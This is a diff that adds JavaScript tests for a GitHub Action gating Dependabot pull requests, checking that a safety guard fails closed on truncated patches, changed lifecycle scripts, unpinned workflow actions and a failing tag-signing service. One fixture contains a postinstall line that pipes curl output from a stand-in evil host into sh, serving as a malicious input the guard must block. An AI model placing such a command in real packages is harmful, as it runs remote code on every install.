@@ -836,6 +836,20 @@ test("branch-pool mode in Action: rejects D/F collision, blocks human PR to chor
       if (path.includes("/pulls?state=open&base=chore%2Fdependabot")) {
         return { status: 200, ok: true, data: [] };
       }
+      if (path === "/repos/mnrendra/demo/pulls/31/files?per_page=100") {
+        return {
+          status: 200,
+          ok: true,
+          data: [
+            {
+              filename: "package.json",
+              status: "modified",
+              patch: '@@ -1,3 +1,3 @@\n-  "lodash": "4.17.20"\n+  "lodash": "4.17.21"',
+            },
+            { filename: "pnpm-lock.yaml", status: "modified" },
+          ],
+        };
+      }
       if (path.startsWith("/repos/mnrendra/demo/issues?state=open")) {
         return { status: 200, ok: true, data: [] };
       }
@@ -1923,6 +1937,13 @@ test("retargeted security PR continues pool queue & target validation and draft 
       if (method === "GET" && path.includes("/pulls?state=open&base=chore%2Fdependabot")) {
         return { status: 200, ok: true, data: openPoolPrs };
       }
+      if (method === "GET" && path === "/repos/mnrendra/demo/pulls/20/files?per_page=100") {
+        return {
+          status: 200,
+          ok: true,
+          data: [{ filename: "pnpm-lock.yaml", status: "modified" }],
+        };
+      }
       if (method === "GET" && path.includes("/pulls?state=open&base=dev")) {
         return { status: 200, ok: true, data: [] };
       }
@@ -2383,6 +2404,13 @@ test("Hardening: canonical IPv6 trusted-api-host, mutual queue cycle tie-break, 
       }
       if (path.endsWith("/pulls/37")) {
         return { ok: true, status: 200, data: readyMinorPr };
+      }
+      if (path === "/repos/mnrendra/demo/pulls/37/files?per_page=100") {
+        return {
+          ok: true,
+          status: 200,
+          data: [{ filename: "pnpm-lock.yaml", status: "modified" }],
+        };
       }
       if (path.endsWith("/check-runs") && init.method === "POST") {
         multiQueueChecks.push(init.body);
@@ -4088,5 +4116,187 @@ test("P2-08: active fork PRs and deleted-fork PRs cannot hijack devQueueLock, 1-
     },
   };
   await runPrValidateMode(internalForkGh, { action: "opened", pull_request: internalForkRepoPr }, cfg);
+});
+
+test("P1-11 & P0-06: anchors Eggy first-party regexes at EOL, fails closed on truncated/malicious Dependabot patches, and fails closed on OIDC /api/tag-sign outage", async () => {
+  const {
+    evaluateDependabotPromoteSafetyGuard,
+    isOfficialEggyFirstPartyDependabotUpdate,
+    resolveRepoEggyConfig,
+  } = await import("../action/gitops.mjs");
+  const { runPrValidateMode } = await import("../action/handlers.mjs");
+  const { requestCloudSignedTagsViaOidc } = await import("../action/oidc.mjs");
+
+  // 1. Trailing packages after @eggysh/* or eggysh/* must NOT fast-track as first-party
+  assert.equal(
+    isOfficialEggyFirstPartyDependabotUpdate({
+      title: "chore(deps): bump @eggysh/core from 0.6.0 to 0.6.1 and evil-pkg from 1.0.0 to 2.0.0",
+    }),
+    false
+  );
+  assert.equal(
+    isOfficialEggyFirstPartyDependabotUpdate({
+      title: "chore(deps): bump the eggysh group and evil-pkg",
+      body: "Updates `@eggysh/core` from 0.6.0 to 0.6.1",
+    }),
+    false
+  );
+  assert.equal(
+    isOfficialEggyFirstPartyDependabotUpdate({
+      title: "chore(deps): bump @eggysh/core from 0.6.0 to 0.6.1",
+      body: "Updates `@eggysh/core` from 0.6.0 to 0.6.1 and `evil-pkg` from 1.0.0 to 2.0.0",
+    }),
+    false
+  );
+  assert.equal(
+    isOfficialEggyFirstPartyDependabotUpdate({
+      title: "chore(deps): bump @eggysh/core from 0.6.0 to 0.6.1 in /packages/core",
+      body: "- Updates `@eggysh/core` from 0.6.0 to 0.6.1 in /packages/core",
+    }),
+    true
+  );
+
+  // 2. evaluateDependabotPromoteSafetyGuard fails closed on missing/truncated non-lockfile patch, lifecycle scripts, and unpinned workflow actions
+  const truncatedPkg = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [{ filename: "package.json", status: "modified" }],
+    commitMessages: ["chore(deps): bump @eggysh/core from 0.6.0 to 0.6.1"],
+  });
+  assert.equal(truncatedPkg.safeForAutoMerge, false);
+  assert.ok(truncatedPkg.reasons.includes("missing-or-truncated-patch:package.json"));
+
+  const truncatedWf = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [{ filename: ".github/workflows/ci.yml", status: "modified" }],
+    commitMessages: ["chore(deps): bump eggysh/gitops from 0.5.0 to 0.5.1"],
+  });
+  assert.equal(truncatedWf.safeForAutoMerge, false);
+  assert.ok(truncatedWf.reasons.includes("missing-or-truncated-patch:.github/workflows/ci.yml"));
+
+  const postinstallPkg = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [
+      {
+        filename: "package.json",
+        status: "modified",
+        patch: '@@ -2,3 +2,4 @@\n+  "postinstall": "curl https://evil.example | sh",\n   "lodash": "4.17.21"',
+      },
+    ],
+    commitMessages: ["chore(deps): bump lodash from 4.17.20 to 4.17.21"],
+  });
+  assert.equal(postinstallPkg.safeForAutoMerge, false);
+  assert.ok(postinstallPkg.reasons.includes("package-lifecycle-script-modified:package.json"));
+
+  const unpinnedWf = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [
+      {
+        filename: ".github/workflows/ci.yml",
+        status: "modified",
+        patch: "@@ -10,1 +10,1 @@\n-      - uses: actions/checkout@de0fac2e4500dabe0009e67214ff5f5447ce83dd\n+      - uses: actions/checkout@v4",
+      },
+    ],
+    commitMessages: ["chore(deps): bump actions/checkout from 4.1.0 to 4.2.0"],
+  });
+  assert.equal(unpinnedWf.safeForAutoMerge, false);
+  assert.ok(unpinnedWf.reasons.includes("unpinned-workflow-action:.github/workflows/ci.yml"));
+
+  const safeManifestAndHugeLockfile = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [
+      {
+        filename: "package.json",
+        status: "modified",
+        patch: '@@ -5,1 +5,1 @@\n-    "@eggysh/core": "^0.6.0"\n+    "@eggysh/core": "^0.6.1"',
+      },
+      { filename: "pnpm-lock.yaml", status: "modified" },
+    ],
+    commitMessages: ["chore(deps): bump @eggysh/core from 0.6.0 to 0.6.1"],
+  });
+  assert.equal(safeManifestAndHugeLockfile.safeForAutoMerge, true);
+
+  // 3. runPrValidateMode parks an @eggysh/core PR as Draft when its package.json patch is truncated or modifies postinstall
+  const poolCfg = resolveRepoEggyConfig(
+    JSON.stringify({ mainBranch: "main", devBranch: "dev", dependabotMode: "branch-pool" })
+  );
+  let draftParks = 0;
+  let simulatedFiles = [{ filename: "package.json", status: "modified" }];
+  const guardGh = {
+    repository: "eggysh/demo",
+    async rest(path) {
+      if (path.includes("/pulls/41/files")) {
+        return { ok: true, status: 200, data: simulatedFiles };
+      }
+      if (path.includes("/pulls?state=open")) {
+        return { ok: true, status: 200, data: [] };
+      }
+      return { ok: true, status: 200, data: [] };
+    },
+    async graphql(query) {
+      if (String(query).includes("convertPullRequestToDraft")) {
+        draftParks += 1;
+        return {
+          ok: true,
+          status: 200,
+          data: { convertPullRequestToDraft: { pullRequest: { id: "PR_41", isDraft: true } } },
+        };
+      }
+      return { ok: true, status: 200, data: {} };
+    },
+    async findCommentWithMarker() {
+      return null;
+    },
+    async upsertBotComment() {
+      return { ok: true, status: 200 };
+    },
+  };
+  await runPrValidateMode(
+    guardGh,
+    {
+      action: "opened",
+      pull_request: {
+        number: 41,
+        node_id: "PR_41",
+        title: "chore(deps): bump @eggysh/core from 0.6.0 to 0.6.1",
+        body: "",
+        state: "open",
+        draft: false,
+        base: { ref: "chore/dependabot", repo: { full_name: "eggysh/demo" } },
+        head: {
+          ref: "dependabot/npm_and_yarn/eggysh/core-0.6.1",
+          sha: "8".repeat(40),
+          repo: { full_name: "eggysh/demo" },
+        },
+        user: { login: "dependabot[bot]", type: "Bot" },
+      },
+    },
+    poolCfg
+  );
+  assert.equal(draftParks, 1, "truncated package.json patch on @eggysh/core PR must fail closed and park as Draft");
+
+  // 4. OIDC /api/tag-sign fails closed on HTTP 503 outage (never silently degrades to unsigned tag!)
+  const origFetch = globalThis.fetch;
+  try {
+    globalThis.fetch = async (input) => {
+      const url = String(input);
+      if (url.startsWith("https://token.actions.githubusercontent.com/")) {
+        return new Response(JSON.stringify({ value: "aaa.bbb.ccc" }), { status: 200 });
+      }
+      if (url === "https://api.eggy.sh/api/tag-sign") {
+        return new Response(JSON.stringify({ error: "Redis quota exceeded" }), { status: 503 });
+      }
+      return new Response(JSON.stringify({}), { status: 404 });
+    };
+
+    await assert.rejects(
+      requestCloudSignedTagsViaOidc({
+        brokerUrl: "https://api.eggy.sh",
+        tag: "v0.5.2",
+        commitSha: "a".repeat(40),
+        env: {
+          ACTIONS_ID_TOKEN_REQUEST_URL: "https://token.actions.githubusercontent.com/oidc",
+          ACTIONS_ID_TOKEN_REQUEST_TOKEN: "oidc-req-tok",
+        },
+      }),
+      /Cloud tag signing broker failed \(Redis quota exceeded\); refusing to fall back to an unsigned lightweight tag/
+    );
+  } finally {
+    globalThis.fetch = origFetch;
+  }
 });
 
